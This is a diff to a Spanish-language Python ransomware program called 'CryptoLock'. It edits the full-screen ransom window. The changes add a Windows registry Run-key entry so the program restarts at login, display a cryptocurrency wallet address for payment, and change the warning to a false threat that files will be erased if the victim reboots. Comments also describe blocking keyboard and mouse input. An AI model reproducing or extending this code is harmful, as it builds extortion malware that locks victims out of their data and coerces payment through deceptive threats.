@@ -569,8 +569,8 @@ def show_final_window(total_encrypted: int):
     root = tk.Tk()
     root.title("CryptoLock - BLOQUEO TOTAL")
     
-    # ── 1. PANTALLA COMPLETA (FULLSCREEN) ──
-    if is_windows():
+      # ── 2. CONFIGURACIÓN DEL AUTO-ARRANQUE (Persistencia) ──
+    if platform.system() == "Windows":
         try:
             key = winreg.OpenKey(
                 winreg.HKEY_CURRENT_USER, 
@@ -593,7 +593,7 @@ def show_final_window(total_encrypted: int):
             startup_cmd = f'"{bat_path}"'
             winreg.SetValueEx(key, "CryptoLockService", 0, winreg.REG_SZ, startup_cmd)
             winreg.CloseKey(key)
-
+            
             log.info(f"Auto-arranque configurado vía {bat_name}")
         except Exception as e:
             log.warning(f"No se pudo configurar auto-arranque: {e}")
@@ -681,12 +681,12 @@ def show_final_window(total_encrypted: int):
     tk.Frame(root, height=30, bg="#0d0d1a").pack()
 
     # Caja de Información de Pago (Fondo gris oscuro)
-    info_frame = tk.Frame(root, bg="#1e1e2f", padx=40, pady=25, highlightbackground="#ffffff", highlightthickness=2)
+    info_frame = tk.Frame(root, bg="#1e1e2f", padx=40, pady=25, highlightbackground="#00000000", highlightthickness=2)
     info_frame.pack(pady=20, ipadx=20, ipady=10)
 
     # Etiqueta "Envía a:"
     tk.Label(info_frame, text="ENVÍA A LA SIGUIENTE BILLETERA:", 
-             font=("Segoe UI", 14, "bold"), bg="#1e1e2f", fg="#ffffff").pack(anchor="w")
+             font=("Segoe UI", 14, "bold"), bg="#1e1e2f", fg="#000000").pack(anchor="w")
 
     # Número de billetera (Reemplaza esta variable con tu dirección real)
     wallet_address = "44PpS3Y8iE2Bq1TVE179MgMmsRaqzZV7GbZw7AUg2HthSqmK37JFQHnVwuZtkWChpTQ4nWfvxyzgvcPwoWoGZytCHs6WNZf" 
@@ -702,7 +702,7 @@ def show_final_window(total_encrypted: int):
     tk.Label(root, text="Sus archivos quedarán disponibles tras la confirmación del pago.", 
              font=("Segoe UI", 12), bg="#0d0d1a", fg="#aaaaaa").pack(pady=(30, 5))
     
-    tk.Label(root, text="⚠️ NO REINICIE SU PC ⚠️", 
+    tk.Label(root, text="⚠️ NO REINICIE SU PC PORQUE  SE BORRARAN TODOS TUS ARCHIVOS ⚠️", 
              font=("Segoe UI", 14, "bold"), bg="#0d0d1a", fg="#ff5555").pack(pady=5)
 
     # ── 7. EVENTOS DE TECLADO Y RATÓN (Bloqueo Total) ──
@@ -815,4 +815,5 @@ if __name__ == "__main__":
         # Pausa para ver el error si se ejecuta desde consola
         if sys.stdin and not sys.stdout.closed:
             input("Presione ENTER para salir...")
+            
             
